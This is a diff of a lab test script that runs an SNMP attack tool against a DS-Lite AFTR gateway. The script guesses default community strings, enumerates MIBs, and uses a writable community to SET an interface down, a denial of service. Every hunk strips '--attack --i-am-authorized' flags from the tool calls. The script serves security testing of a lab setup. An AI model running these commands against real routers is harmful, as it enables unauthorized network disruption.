@@ -83,7 +83,7 @@ else no "no conntrack binding generated - cannot prove a live leak"; fi
 
 # ---------------------------------------------------------------- 1. RECON (agent + community discovery)
 echo "== snmp-recon: discover the agent and which communities answer =="
-on attacker $PT snmp snmp-recon -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-recon -i eth1 \
    --target "$AFTR_V6" --agent "$AFTR_V6" --agent-mac "$AFTR_MAC" \
    --communities "public,private,cable,cisco" --timeout 4 >/tmp/snmp-recon.log 2>&1
 sed 's/^/    /' /tmp/snmp-recon.log
@@ -115,7 +115,7 @@ send(IP(src='${INNER_SRC}', dst='${SERVER_V4}')/UDP(sport=${FLOW_SPORT}, dport=5
 " >/dev/null 2>&1
 on b4 ping -c1 -W2 -I "$INNER_SRC" "$SERVER_V4" >/dev/null 2>&1
 sleep 0.5
-on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-transition-enum -i eth1 \
    --target "$AFTR_V6" --agent "$AFTR_V6" --agent-mac "$AFTR_MAC" \
    --community public --mib both --max-rows 50 --timeout 4 >/tmp/snmp-enum.log 2>&1
 sed 's/^/    /' /tmp/snmp-enum.log
@@ -141,7 +141,7 @@ echo "== snmp-set-abuse: flip the writable ifAdminStatus; confirm from BOTH vant
 # --base-oid) of the ifAdminStatus column, whose reply the attacker receives. This makes the
 # operational effect ATTACKER-OBSERVABLE, not just lab-instrumented.
 read_adminstatus_as_attacker(){  # -> prints the served ifAdminStatus.2 value (1 up / 2 down)
-  on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+  on attacker $PT snmp snmp-transition-enum -i eth1 \
      --target "$AFTR_V6" --agent "$AFTR_V6" --agent-mac "$AFTR_MAC" \
      --community public --base-oid "1.3.6.1.2.1.2.2.1.7" --max-rows 5 --timeout 4 2>/dev/null \
    | sed 's/\x1b\[[0-9;]*m//g' \
@@ -157,7 +157,7 @@ PRE_PING=$(on b4 ping -c2 -W2 -I "$INNER_SRC" "$SERVER_V4" 2>&1 | grep -oE '[0-9
 echo "  [lab-instrumented] pre-SET aftr0=${PRE_LINK#*: } ; B4->server ping ${PRE_PING:-0}/2"
 
 echo "  -- (a) private community: SET ifAdminStatus.2 = 2 (down) --"
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$AFTR_V6" --agent "$AFTR_V6" --agent-mac "$AFTR_MAC" \
    --community private --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/snmp-set-priv.log 2>&1
@@ -197,7 +197,7 @@ echo "  -- (b) public (read-only) community: SET must be REFUSED --"
 # Fully restore the softwire first (link UP *and* re-add the route the down flushed) so this
 # sub-test is clean and leaves the lab usable.
 restore_softwire; sleep 0.5
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$AFTR_V6" --agent "$AFTR_V6" --agent-mac "$AFTR_MAC" \
    --community public --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/snmp-set-pub.log 2>&1
